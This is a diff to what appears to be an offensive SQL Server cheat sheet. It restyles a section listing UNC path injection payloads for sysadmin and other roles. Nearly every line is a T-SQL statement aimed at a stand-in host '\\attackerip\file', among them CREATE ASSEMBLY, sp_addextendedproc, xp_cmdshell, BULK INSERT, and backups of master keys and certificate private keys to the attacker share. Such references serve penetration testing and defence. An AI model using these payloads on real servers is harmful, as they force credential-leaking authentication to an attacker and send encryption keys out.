@@ -56,92 +56,125 @@ Notes: The Public role can't actually execute the RESTORE, but the UNC path is r
 
 Recommendation: Apply MS16-136. No patch available for SQL Server 2008 and prior.
 
-------------------------------------------------------
--- Executable by the Sysadmin fixed server
--- and with other non Public roles / privileges
-------------------------------------------------------
--- Note: Almost every function and stored procedure that supports a file path allows UNC paths by design.
+-----------------------------------------------------------------------
+## UNC Path Injections: Executable by Sysadmin and Other Roles
 
+Note: Almost every stored procedure/function listed below supports UNC file paths by design.
+
+**CREATE ASSEMBLY**
+<pre>
 -- Create assembly
-CREATE ASSEMBLY HelloWorld FROM '\\attackerip\file' WITH PERMISSION_SET = SAFE;  
+CREATE ASSEMBLY HelloWorld FROM '\\attackerip\file' WITH PERMISSION_SET = SAFE;
 GO
+</pre>
 
+<pre>
 -- Add exteneded stored procedure
 sp_addextendedproc 'xp_hello','\\attackerip\file'
+</pre>
 
+<pre>
 -- Create Certificate
 CREATE CERTIFICATE testing123  
     FROM EXECUTABLE FILE = '\\attackerip\file';
 GO  
+</pre>
 
+<pre>
 -- Backup Certificate
 BACKUP CERTIFICATE test01 TO FILE = '\\attackerip\file'
 	WITH PRIVATE KEY (decryption by password = 'superpassword',
 	FILE = '\\attackerip\file',
 	encryption by password = 'superpassword');
 go
+</pre>
 
+<pre>
 -- Backup to file - Master Key
 BACKUP MASTER KEY TO FILE = '\\attackerip\file'
 	ENCRYPTION BY PASSWORD = 'password'
 GO
+</pre>
 
+<pre>
 -- Backup to file - Service Master Key
 BACKUP SERVICE MASTER KEY TO FILE = '\\attackerip\file'
 	ENCRYPTION BY PASSWORD = 'password'
 go
+</pre>
 
+<pre>
 -- Restore from file - Master Key
 RESTORE MASTER KEY FROM FILE = '\\attackerip\file'
 	DECRYPTION BY PASSWORD = 'password'
 	ENCRYPTION BY PASSWORD = 'password'
 go
+</pre>
 
+<pre>
 -- Restore from file - Service Master Key
 RESTORE SERVICE MASTER KEY FROM FILE = '\\attackerip\file'
 	DECRYPTION BY PASSWORD = 'password'
 go
+</pre>
 
+<pre>
 -- Read data from file - Bulk insert 1
 CREATE TABLE #TEXTFILE (column1 NVARCHAR(100))
 BULK INSERT #TEXTFILE FROM '\\attackerip\file' 
 DROP TABLE #TEXTFILE
+</pre>
 
+<pre>
 -- Read data from file - Bulk insert 2
 CREATE TABLE #TEXTFILE (column1 NVARCHAR(100))
 BULK INSERT #TEXTFILE FROM '\\attackerip\file' 
 WITH (FORMATFILE = '\\testing21\file')
 DROP TABLE #TEXTFILE
+</pre>
 
+<pre>
 -- Read data from a file - fn_xe_file_target_read_file
 SELECT * FROM sys.fn_xe_file_target_read_file ('\\attackerip\file','\\attackerip\file',null,null)
 GO
+</pre>
 
+<pre>
 -- Read data from a file - fn_get_audit_file
 SELECT * FROM sys.fn_get_audit_file ('\\attackerip\file','\\attackerip\file',default,default);  
 GO  
+</pre>
 
+<pre>
 -- Create Server Audit to File
 CREATE SERVER AUDIT TESTING TO FILE ( FILEPATH = '\\attackerip\file');
 GO
+</pre>
 
+<pre>
 -- Install a cryptographic provider  
 sp_configure 'EKM provider enabled',1
 RECONFIGURE
 GO
 CREATE CRYPTOGRAPHIC PROVIDER SecurityProvider FROM FILE = '\\attackerip\file';  
 GO
+</pre>
 
+<pre>
 -- External file format - Azure only
 CREATE EXTERNAL FILE FORMAT myfileformat WITH (FORMATFILE = '\\testing21\file');
 GO 
+</pre>
 
+<pre>
 -- xp_subdirs
 xp_subdirs '\\attackerip\file'
+</pre>
 
+<pre>
 -- xp_cmdshell 
 xp_cmdshell 'dir \\attackerip\file'
-
+</pre>
 
 -- OpenRowSet 
 General Notes:
